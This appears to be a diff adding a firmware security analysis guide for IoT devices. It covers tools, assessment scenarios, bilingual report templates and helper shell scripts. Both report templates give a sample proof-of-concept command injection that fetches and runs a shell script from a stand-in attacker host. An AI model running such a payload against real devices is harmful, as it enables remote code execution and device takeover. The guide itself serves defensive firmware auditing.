+| **Brotli Compression** | High-ratio compression algorithm used in Android OTA partition images |
+| **Android OTA** | Over-The-Air update mechanism for Android devices, often uses A/B partition scheme |
+| **RK3588** | Rockchip ARM SoC commonly used in Android IoT devices and LED display controllers |
+| **Init Scripts** | Android startup configuration files (.rc) that define services and startup behavior |
+| **Kernel Exploit Vectors** | Dangerous kernel functions and symbols that can be abused for privilege escalation |
+
+## Tools & Systems
+
+- **binwalk**: Firmware extraction and signature scanning tool
+- **Ghidra**: NSA's reverse engineering framework for embedded binary analysis
+- **checksec**: Binary security hardening verification tool
+- **YARA**: Malware signature matching and IOC extraction
+- **firmwalker**: Automated sensitive data discovery in firmware filesystems
+- **EMBA**: Extensible Firmware Analysis Toolkit for automated scanning
+- **unsquashfs**: SquashFS filesystem extraction tool
+- **strings**: Extract readable strings from binary files
+- **brotli**: Decompression tool for Android OTA partition images (.dat.br files)
+- **debugfs**: ext2/ext3/ext4 filesystem debugging and analysis tool
+- **Python 3.x**: Scripting for automated analysis and data extraction
+- **RK3588/Rockchip tools**: Platform-specific analysis for ARM SoC firmware
+
+## Common Scenarios
+
+### Scenario: Enterprise Router Firmware Security Assessment
+
+**Context**: Security team needs to assess the firmware of enterprise routers before deployment to identify hardcoded credentials, known vulnerabilities, and potential backdoors.
+
+**Approach**:
+1. Download firmware from vendor website (firmware.bin)
+2. Run `binwalk -E firmware.bin` to check for encryption
+3. Extract with `binwalk -Me firmware.bin`
+4. Discover hardcoded credentials: `grep -rn "password" extracted-root/etc/`
+5. Find SUID binaries: `find extracted-root/ -perm -4000`
+6. Check BusyBox version for known CVEs
+7. Analyze web server CGI scripts for command injection
+8. Review startup scripts for persistence mechanisms
+
+**Expected Findings**:
+- Default credentials in `/etc/shadow`
+- Outdated BusyBox with multiple CVEs
+- CGI scripts vulnerable to command injection
+- Telnet enabled with default credentials
+- Missing firmware signature verification
+
+### Scenario: IoT Device Malware Investigation
+
+**Context**: Suspicious IoT device behavior indicates potential firmware compromise. Need to identify backdoors and extract IOCs.
+
+**Approach**:
+1. Extract firmware from device using SPI programmer or download from vendor
+2. Perform entropy analysis: `binwalk -E firmware.bin`
+3. Extract filesystem and compare with known-good firmware
+4. YARA scan for known IoT malware families (Mirai, Gafgyt)
+5. Analyze startup scripts for persistence mechanisms
+6. Extract strings from modified binaries for C2 infrastructure
+7. Document all new files and modified configurations
+8. Extract IOCs (IPs, domains, file hashes)
+
+**Malware Indicators**:
+- Modified `/etc/init.d/rcS` with backdoor startup
+- New binaries in `/usr/bin/` not in vendor firmware
+- Reverse shell scripts in cron jobs
+- Hardcoded C2 server IPs in binaries
+- Attacker's SSH authorized_keys file
+
+## Output Format
+
+**🌟 中文报告输出要求**: 所有分析结果必须使用中文输出完整的测试结果和过程文档，包括详细的分析步骤、发现的安全问题、修复建议和风险评级。
+
+Generate comprehensive firmware analysis reports in both Chinese and English:
+
+### 中文报告模板 (Chinese Report Template) - **主要输出格式**
+
+```markdown
+# IoT固件静态分析报告
+
+## 执行摘要
+- **固件**: 厂商 型号X100 (v2.3.1)
+- **分析日期**: [当前日期]
+- **整体风险等级**: 严重/高危/中危/低危
+- **关键发现**: [关键问题简要概述]
+
+## 固件元数据
+- **文件名**: [实际文件名及扩展名]
+- **文件大小**: [文件大小]
+- **MD5哈希**: [哈希值]
+- **SHA256哈希**: [哈希值]
+- **架构**: ARM/MIPS/x86等
+- **文件系统**: SquashFS + JFFS2等
+- **加密状态**: 无加密/已加密/已打包
+- **容器格式**: [检测到的厂商特定格式]
+
+## 严重发现
+
+### [CVE-xxxx-xxxx] 硬编码Root凭据
+**严重性**: 严重 (CVSS 9.8)
+**位置**: `/etc/shadow`
+**描述**: Root密码硬编码为"router123"
+**影响**: 完全设备控制
+**证据**:
+```
+root:$1$abcdef$hashedpassword:18539:0:99999:7:::
+```
+**修复建议**: 立即更改默认凭据
+
+### [自定义] Web界面命令注入
+**严重性**: 严重 (CVSS 9.6)
+**位置**: `/www/cgi-bin/admin.cgi`
+**描述**: 未过滤的用户输入传递给system()
+**漏洞验证**: `; wget http://attacker.com/shell.sh | sh`
+**影响**: 以root权限远程代码执行
+
+## 高危发现
+- 过时的BusyBox v1.19.4 (45+个CVE漏洞)
+- 多个存在漏洞的SUID二进制文件
+- 使用默认凭据启用的Telnet
+- 缺少固件签名验证
+
+## 中危发现
+- 启用了SSL/TLS弱加密算法
+- 固件更新无完整性检查
+- 生产环境启用了调试接口
+
+## 威胁指标和工件
+**C2服务器**: [如检测到恶意软件则列IP地址]
+**后门哈希**: [可疑二进制文件的SHA256]
+**SSH密钥**: [如发现未授权密钥则列出]
+**域名**: [如存在可疑域名则列出]
+
+## 修复建议
+1. 更新到最新固件版本
+2. 更改所有默认凭据
+3. 实施固件签名验证
+4. 禁用Telnet和不必要的服务
+5. 如可用则启用安全启动
+
+## 附录
+- 完整文件列表
+- 所有二进制分析结果
+- 完整漏洞扫描输出
+- 网络配置分析
+```
+
+### English Report Template (for international compatibility)
+
+```markdown
+# IoT Firmware Static Analysis Report
+
+## Executive Summary
+- **Firmware**: Vendor Model X100 (v2.3.1)
+- **Analysis Date**: [Current Date]
+- **Overall Risk Level**: Critical/High/Medium/Low
+- **Key Findings**: [Brief summary of critical issues]
+
+## Firmware Metadata
+- **File**: [actual filename with extension]
+- **Size**: [file size]
+- **MD5**: [hash]
+- **SHA256**: [hash]
+- **Architecture**: ARM/MIPS/x86/etc.
+- **Filesystem**: SquashFS + JFFS2/etc.
+- **Encryption**: None/Encrypted/Packed
+- **Container Format**: [vendor-specific if detected]
+
+## Critical Findings
+
+### [CVE-xxxx-xxxx] Hardcoded Root Credentials
+**Severity**: Critical (CVSS 9.8)
+**Location**: `/etc/shadow`
+**Description**: Root password hardcoded as "router123"
+**Impact**: Complete device compromise
+**Evidence**:
+```
+root:$1$abcdef$hashedpassword:18539:0:99999:7:::
+```
+
+### [CUSTOM] Command Injection in Web Interface
+**Severity**: Critical (CVSS 9.6)
+**Location**: `/www/cgi-bin/admin.cgi`
+**Description**: Unsanitized user input passed to system()
+**PoC**: `; wget http://attacker.com/shell.sh | sh`
+**Impact**: Remote code execution as root
+
+## High-Risk Findings
+- Outdated BusyBox v1.19.4 (45+ CVEs)
+- Multiple SUID binaries with vulnerabilities
+- Telnet enabled with default credentials
+- Missing firmware signature verification
+
+## Medium-Risk Findings
+- SSL/TLS weak ciphers enabled
+- Firmware update without integrity check
+- Debug interfaces enabled in production
+
+## IOCs and Artifacts
+**C2 Servers**: [IP addresses if malware detected]
+**Backdoor Hashes**: [SHA256 of suspicious binaries]
+**SSH Keys**: [Unauthorized keys if found]
+**Domains**: [Suspicious domains if present]
+
+## Recommendations
+1. Update to latest firmware version
+2. Change all default credentials
+3. Implement firmware signature verification
+4. Disable Telnet and unused services
+5. Enable secure boot if available
+
+## Appendix
+- Full file listing
+- All binary analysis results
+- Complete vulnerability scan output
+- Network configuration analysis
+```
+
+## Analysis Best Practices
+
+1. **Document everything**: Keep detailed notes of commands run and findings
+2. **Hash verification**: Always verify firmware integrity before analysis
+3. **Version control**: Store analysis results with firmware metadata
+4. **Safe analysis**: Use isolated VMs for potentially malicious firmware
+5. **Baseline comparison**: Compare with known-good firmware when possible
+6. **Automate when possible**: Create scripts for repetitive analysis tasks
+7. **Report clearly**: Structure findings for both technical and executive audiences
+8. **中文报告优先**: All analysis results must be output in Chinese with complete process documentation
+
+## 中文分析报告和过程文档要求
+
+### 📋 **中文报告输出标准**
+
+**强制性要求**: 所有IoT固件静态分析结果必须使用中文输出，包含完整的测试过程和结果文档。
+
+#### 报告结构要求
+
+**1. 分析过程文档** (Analysis Process Documentation)
+```markdown
+# IoT固件安全分析过程文档
+
+## 分析环境
+- **分析时间**: [YYYY-MM-DD HH:MM:SS]
+- **分析人员**: [分析人员/团队]
+- **工具版本**: 
+  - binwalk: [版本]
+  - Python: [版本]
+  - 其他工具: [版本列表]
+- **分析环境**: [操作系统/虚拟机配置]
+
+## 分析步骤记录
+
+### 步骤1: 固件基本信息收集
+**执行时间**: [时间戳]
+**执行命令**:
+```bash
+file <firmware_file>
+ls -lh <firmware_file>
+md5sum <firmware_file>
+sha256sum <firmware_file>
+```
+**执行结果**:
+[详细的命令输出结果]
+**分析结论**: [基于结果的分析结论]
+
+### 步骤2: 熵分析
+**执行时间**: [时间戳]
+**执行命令**:
+```bash
+binwalk -E <firmware_file>
+```
+**执行结果**:
+[熵分析输出]
+**分析结论**: [加密/压缩状态判断]
+
+### 步骤3: 固件提取
+**执行时间**: [时间戳]
+**执行命令**:
+```bash
+binwalk -Me <firmware_file>
+```
+**提取目录结构**:
+[目录树结构]
+**关键文件识别**: [重要文件列表]
+```
+
+**2. 安全发现报告** (Security Findings Report)
+```markdown
+# 安全发现报告
+
+## 严重安全发现
+
+### 🚨 发现1: [安全问题标题]
+**风险等级**: 严重
+**CVSS评分**: [评分]
+**影响范围**: [受影响的组件/功能]
+**技术细节**:
+- **漏洞位置**: [具体文件路径和行号]
+- **漏洞类型**: [漏洞分类]
+- **利用难度**: [容易/中等/困难]
+- **影响描述**: [详细的影响说明]
+
+**漏洞证据**:
+```bash
+[具体的代码片段或配置文件内容]
+```
+
+**修复建议**:
+1. [具体的修复步骤]
+2. [代码级别修复建议]
+3. [配置级别修复建议]
+4. [验证修复的方法]
+```
+
+#### 中文报告模板完整版
+
+```markdown
+# IoT固件静态安全分析报告
+
+## 文档信息
+- **报告标题**: [设备名称/型号]固件安全分析报告
+- **报告编号**: [唯一编号]
+- **分析日期**: [YYYY-MM-DD]
+- **报告版本**: v1.0
+- **报告状态**: [草稿/已完成]
+- **保密级别**: [内部/机密/绝密]
+
+## 执行摘要
+### 分析概述
+本报告针对[设备名称]型号[型号]的固件进行了全面的静态安全分析。分析发现了[X]个严重安全问题、[Y]个高危问题和[Z]个中危问题。
+
+### 主要发现
+- 🚨 **严重发现1**: [简要描述]
+- 🚨 **严重发现2**: [简要描述]  
+- ⚠️ **高危发现1**: [简要描述]
+
+### 风险评估
+- **整体风险等级**: 严重/高危/中危/低危
+- **可利用性**: 高/中/低
+- **影响程度**: 严重/中等/轻微
+- **修复优先级**: 立即/高/中/低
+
+## 1. 固件信息分析
+
+### 1.1 基本元数据
+| 项目 | 内容 |
+|------|------|
+| 固件文件名 | [文件名] |
+| 文件大小 | [大小] |
+| MD5哈希 | [哈希值] |
+| SHA256哈希 | [哈希值] |
+| 固件版本 | [版本号] |
+| 架构类型 | [ARM/MIPS/x86等] |
+| 文件系统 | [SquashFS/JFFS2等] |
+| 加密状态 | [加密/未加密] |
+
+### 1.2 构建信息
+- **构建时间**: [时间戳]
+- **编译器版本**: [版本信息]
+- **构建环境**: [开发环境信息]
+- **厂商信息**: [制造商名称]
+
+### 1.3 固件结构分析
+**分区布局**:
+- [分区1]: [大小] - [用途]
+- [分区2]: [大小] - [用途]
+- [分区3]: [大小] - [用途]
+
+**文件系统类型**:
+- 主要文件系统: [类型]
+- 配置文件系统: [类型]
+- 数据文件系统: [类型]
+
+## 2. 深度安全分析
+
+### 2.1 Android系统分析 (如适用)
+**系统分区分析**:
+- Android版本: [版本号]
+- 安全补丁级别: [日期]
+- SELinux状态: [启用/禁用/宽松模式] ⚠️
+- 调试功能: [启用/禁用] ⚠️
+
+**网络配置泄露**:
+- 发现IP地址: [数量]个
+- 发现URL: [数量]个  
+- 发现域名: [数量]个
+- MAC地址: [数量]个
+
+### 2.2 内核安全分析
+**内核版本**: [版本信息]
+**关键安全配置**:
+- KASLR: [启用/禁用]
+- Stack Protector: [启用/禁用]
+- CFI: [启用/禁用]
+- SELinux: [状态] ⚠️
+
+**危险内核符号**:
+- [符号1]: [风险描述]
+- [符号2]: [风险描述]
+
+### 2.3 凭据和密钥分析
+**发现的敏感信息**:
+- 硬编码密码: [数量]个
+- API密钥: [数量]个
+- 数据库连接字符串: [数量]个
+- SSH私钥: [数量]个
+- 证书文件: [数量]个
+
+**高危凭据详情**:
+| 类型 | 位置 | 内容摘要 | 风险等级 |
+|------|------|----------|----------|
+| [类型] | [路径] | [描述] | [等级] |
+
+### 2.4 启动配置分析
+**启动服务统计**:
+- 总服务数: [数量]
+- 网络服务: [数量]
+- 系统服务: [数量]
+- 调试服务: [数量] ⚠️
+
+**系统属性安全**:
+- `ro.debuggable`: [值] ⚠️
+- `ro.secure`: [值]
+- `persist.sys.usb.config`: [值]
+
+## 3. 安全发现详情
+
+### 3.1 严重安全发现
+
+#### 🚨 发现1: [安全问题标题]
+**CVE编号**: [如适用]
+**CVSS评分**: [评分]
+**风险等级**: 严重
+
+**技术细节**:
+- **漏洞位置**: `[文件路径]:[行号]`
+- **漏洞类型**: [分类]
+- **影响组件**: [组件名称]
+- **利用前提**: [利用条件]
+
+**漏洞描述**:
+[详细的漏洞描述，包括技术原理和攻击场景]
+
+**漏洞证据**:
+```bash
+[代码片段或配置内容]
+```
+
+**影响评估**:
+- **机密性影响**: [高/中/低]
+- **完整性影响**: [高/中/低]
+- **可用性影响**: [高/中/低]
+- **权限提升**: [是/否]
+- **远程利用**: [是/否]
+
+**修复建议**:
+1. **短期缓解**: [临时修复方案]
+2. **长期修复**: [永久修复方案]
+3. **验证方法**: [修复验证步骤]
+
+### 3.2 高危安全发现
+
+#### ⚠️ 发现1: [安全问题标题]
+**CVSS评分**: [评分]
+**风险等级**: 高危
+
+[按照严重发现的格式详细描述]
+
+### 3.3 中危安全发现
+
+#### 🔶 发现1: [安全问题标题]
+**CVSS评分**: [评分]
+**风险等级**: 中危
+
+[简化版描述]
+
+## 4. 威胁指标和工件
+
+### 4.1 网络威胁指标
+**IP地址**:
+- [IP1]: [地理位置] - [威胁等级]
+- [IP2]: [地理位置] - [威胁等级]
+
+**域名**:
+- [域名1]: [威胁描述]
+- [域名2]: [威胁描述]
+
+**URL**:
+- [URL1]: [威胁描述]
+
+### 4.2 文件哈希
+**可疑文件**:
+- 文件: `[文件路径]`
+- SHA256: `[哈希值]`
+- 威胁等级: [等级]
+- 检测率: [VirusTotal检测率]
+
+### 4.3 已知恶意软件特征
+- [恶意软件家族]: [检测结果]
+- [YARA规则]: [匹配的规则]
+- [行为特征]: [恶意行为描述]
+
+## 5. 合规性评估
+
+### 5.1 安全标准符合性
+- **OWASP IoT Top 10**: [符合/不符合] - [详细说明]
+- **CWE-262**: [符合/不符合]
+- **CWE-359**: [符合/不符合]
+- **行业基线**: [符合/不符合]
+
+### 5.2 法律法规符合性
+- **网络安全法**: [评估结果]
+- **数据保护法**: [评估结果]
+- **行业标准**: [评估结果]
+
+## 6. 修复建议和优先级
+
+### 6.1 立即修复 (严重风险)
+1. **[问题1]**
+   - 修复步骤: [详细步骤]
+   - 预计时间: [时间估算]
+   - 验证方法: [验证步骤]
+
+### 6.2 高优先级修复 (高危风险)
+1. **[问题1]**
+   - 修复步骤: [详细步骤]
+   - 预计时间: [时间估算]
+
+### 6.3 中优先级修复 (中危风险)
+1. **[问题1]**
+   - 修复步骤: [详细步骤]
+
+## 7. 附录
+
+### 7.1 分析工具和方法
+- **静态分析工具**: [工具列表和版本]
+- **分析方法**: [分析流程说明]
+- **数据库参考**: [漏洞数据库]
+
+### 7.2 完整文件清单
+[所有分析文件的结构化列表]
+
+### 7.3 分析脚本
+[用于自动化分析的脚本代码]
+
+### 7.4 参考文档
+- [相关文档链接]
+- [漏洞公告链接]
+- [最佳实践指南]
+```
+
+#### 分析过程记录要求
+
+**每个分析阶段都必须记录**:
+
+1. **时间戳记录**: 每个操作的精确时间
+2. **命令执行记录**: 完整的命令和参数
+3. **输出结果记录**: 原始输出和分析结果
+4. **分析结论**: 基于结果的专业判断
+5. **下一步行动**: 后续分析计划
+
+**分析过程文档结构**:
+```
+分析过程文档/
+├── 01-固件基本信息收集.md
+├── 02-熵分析.md  
+├── 03-固件提取.md
+├── 04-文件系统分析.md
+├── 05-二进制安全分析.md
+├── 06-凭据搜索.md
+├── 07-内核安全分析.md
+├── 08-启动配置分析.md
+├── 09-网络配置分析.md
+└── 10-综合威胁评估.md
+```
+
+#### 报告质量标准
+
+**中文报告必须满足**:
+
+1. **完整性**: 涵盖所有分析阶段和发现
+2. **准确性**: 技术细节准确无误
+3. **可读性**: 中文表达清晰，专业术语准确
+4. **可操作性**: 提供具体的修复建议和验证方法
+5. **可追溯性**: 所有发现都有证据支撑
+6. **专业性**: 符合行业标准和最佳实践
+
+#### 双语输出要求
+
+**主报告**: 中文（主要输出格式）
+**辅助报告**: 英文（用于国际兼容性）
+
+所有关键发现、技术细节、修复建议都必须在中文报告中详细说明，英文报告作为补充。
+
+## Handling Different Firmware Formats
+
+IoT firmware comes in various formats. Here's how to handle common ones:
+
+**Standard Formats** (binwalk handles well):
+- `.bin`, `.img` - Direct analysis with binwalk
+- `.trx` - May need trx tools after binwalk extraction
+- `.tar`, `.gz`, `.bz2`, `.xz`, `.lzma`, `.7z`, `.rar`, `.zip` - Extract first, then analyze contents
+- `.elf` - ELF executable; analyze with readelf, objdump, Ghidra
+
+**Filesystem Images** (dedicated extraction tools):
+- `.squashfs`, `.sqsh` - Use `unsquashfs -d dest squashfs.img` or `squashfs-tools`
+- `.jffs2` - Use `jffs2reader --extract` or extract with binwalk
+- `.ubi`, `.ubifs` - Use `ubireader_extract_files` or `ubi-utils`
+- `.yaffs2` - Use `yaffs2utils` or extract with binwalk
+- `.cramfs` - Use `cramfsck -x dest cramfs.img` or extract with binwalk
+- `.cpio`, `.cpio.gz` - Use `cpio -idmv < file.img` or `zcat | cpio -idmv`
+
+**Kernel Images**:
+- `.vmlinuz`, `.zImage`, `uImage` - Extract with binwalk or use `extract-ximage`
+- May contain compressed kernel (gzip, LZMA, XZ)
+- After extraction: analyze with `file` and binwalk
+
+**Vendor-Specific Formats** (may require specialized tools):
+- `.enc`, `.encrypted` - Check entropy analysis for encryption patterns
+- `.cap` - Container format; try `binwalk -u` first
+- `.pkg`, `.apk` - Package format; may need vendor unpacking tools
+- `.rom`, `.efi` - Use UEFITool for UEFI firmware analysis
+- `.sys`, `.chk`, `.dlf` - Router/vendor-specific formats; try binwalk first
+- `.rbi` - Reliance Boot Image; use specialized RBI tools
+- `.fw`, `.fw2` - Generic firmware; try binwalk or vendor tools
+- `.dtb` - Device Tree Blob; use `dtc` (device tree compiler) to decompile
+
+**No Extension** (common with vendor downloads):
+- Run `file` command to identify format
+- Check file header (magic bytes) with `hexdump -C firmware | head`
+- Try binwalk regardless of extension
+
+**.nuzip Format** (vendor-specific container):
+```bash
+# Extract .nuzip container
+unzip -l firmware.nuzip                    # List contents
+unzip -o firmware.nuzip -d extracted/       # Extract to directory
+cd extracted/
+
+# Typically contains:
+# firmware.zip - The actual firmware archive
+# metadata.json - Version info, signatures, etc.
+
+# Analyze the ZIP file
+unzip -l firmware.zip                      # List firmware contents
+mkdir firmware_contents
+unzip -o firmware.zip -d firmware_contents/
+
+# Check metadata JSON
+cat metadata.json | jq '.'                 # Pretty-print JSON
+```
+
+**Multi-Stage Firmware** (common in router firmware):
+1. Extract outer container: `binwalk -u firmware.file`
+2. Analyze extracted inner firmware image
+3. Repeat until filesystem is exposed
+
+**Encrypted Firmware Detection**:
+```bash
+# High entropy (>0.9) indicates encryption
+binwalk -E encrypted_firmware.bin
+
+# Common encryption indicators:
+# - Entropy consistently near 1.0
+# - No recognizable headers/magic bytes
+# - Vendor-specific encryption patterns
+```
+
+## Common Pitfalls
+
+- **Missing encrypted firmware**: Always run entropy analysis first
+- **Incomplete extraction**: Use recursive extraction (-Me flag)
+- **Overlooking modified libraries**: Check .so files for backdoors
+- **Ignoring startup scripts**: Critical for persistence analysis
+- **Forgetting web interfaces**: Often contain the most serious vulnerabilities
+- **Not checking version information**: Essential for CVE lookup
+- **Analysis paralysis**: Focus on high-risk findings first
+
+## Automation Scripts
+
+The `scripts/` directory contains utilities for:
+
+- `extract_firmware.sh`: Automated firmware extraction
+- `credential_harvester.py`: Search for credentials and keys
+- `binary_checker.sh`: Batch checksec analysis
+- `version_scanner.py`: Extract version information for CVE lookup
+- `ioc_extractor.py`: Extract IoCs from firmware
+- `docker_analysis_setup.sh`: Docker environment setup script
+- `install_tools.sh`: Automated tool installation script
+
+**Additional utility scripts**:
+
+```bash
+#!/bin/bash
+# docker_analysis_setup.sh - Quick Docker environment setup
+# Usage: ./docker_analysis_setup.sh
+
+set -e
+
+echo "[*] Creating firmware analysis Docker environment..."
+
+# Create persistent container
+docker run -d --name firmware-analysis \
+    -v ~/firmware-work:/workspace \
+    -v ~/firmware-tools:/tools \
+    kalilinux/kali-rolling tail -f /dev/null
+
+echo "[*] Installing tools in container..."
+docker exec firmware-analysis bash -c "
+    apt update && apt upgrade -y
+    apt install -y binwalk squashfs-tools ubireader jffs2reader \
+        yara checksec python3 python3-pip git vim wget \
+        file hexdump xz-utils lzma cpio \
+        libcrypt-cipher-xs-perl liblwp-protocol-https-perl
+    pip3 install binwalk yara-python capstone pyelftools
+"
+
+echo "[+] Docker environment ready!"
+echo "[*] Enter with: docker exec -it firmware-analysis bash"
+```
+
+```bash
+#!/bin/bash
+# quick_scan.sh - Fast firmware security scan
+# Usage: ./quick_scan.sh <firmware_file>
+
+FIRMWARE="$1"
+
+if [ -z "$FIRMWARE" ]; then
+    echo "Usage: $0 <firmware_file>"
+    exit 1
+fi
+
+echo "[*] Quick security scan for: $FIRMWARE"
+echo ""
+
+# Basic info
+echo "=== Firmware Information ==="
+file "$FIRMWARE"
+ls -lh "$FIRMWARE"
+md5sum "$FIRMWARE"
+sha256sum "$FIRMWARE"
+echo ""
+
+# Entropy check
+echo "=== Entropy Analysis ==="
+binwalk -E "$FIRMWARE" | head -20
+echo ""
+
+# Quick scan
+echo "=== Quick Scan ==="
+binwalk "$FIRMWARE"
+echo ""
+
+# Extract if not encrypted
+if ! binwalk -E "$FIRMWARE" | grep -q "Entropy: 1.0"; then
+    echo "[*] Extracting firmware..."
+    binwalk -Me "$FIRMWARE" --run-as=root
+    echo "[+] Extraction complete"
+else
+    echo "[!] Firmware appears encrypted, skipping extraction"
+fi
+```
+
+```bash
+#!/bin/bash
+# binary_security_audit.sh - Batch binary security checks
+# Usage: ./binary_security_audit.sh <extracted_rootfs>
+
+ROOTFS="$1"
+
+if [ -z "$ROOTFS" ]; then
+    echo "Usage: $0 <rootfs_directory>"
+    exit 1
+fi
+
+echo "[*] Performing binary security audit..."
+
+# Find all ELF binaries
+echo "=== Finding ELF binaries ==="
+find "$ROOTFS" -type f -exec file {} \; | grep ELF | cut -d: -f1 > /tmp/binaries.txt
+echo "Found $(wc -l < /tmp/binaries.txt) binaries"
+echo ""
+
+# Check SUID binaries
+echo "=== SUID Binaries ==="
+find "$ROOTFS" -perm -4000 -type f -exec ls -la {} \;
+echo ""
+
+# Check SGID binaries
+echo "=== SGID Binaries ==="
+find "$ROOTFS" -perm -2000 -type f -exec ls -la {} \;
+echo ""
+
+# Run checksec on key binaries
+echo "=== Binary Security Checks ==="
+for binary in $(cat /tmp/binaries.txt | head -20); do
+    if [ -f "$binary" ]; then
+        echo "Checking: $binary"
+        checksec --file="$binary" 2>/dev/null || echo "  checksec failed"
+    fi
+done
+
+echo ""
+echo "[+] Audit complete"
+```
+
+Use these scripts to speed up repetitive analysis tasks and ensure consistency across multiple firmware images.
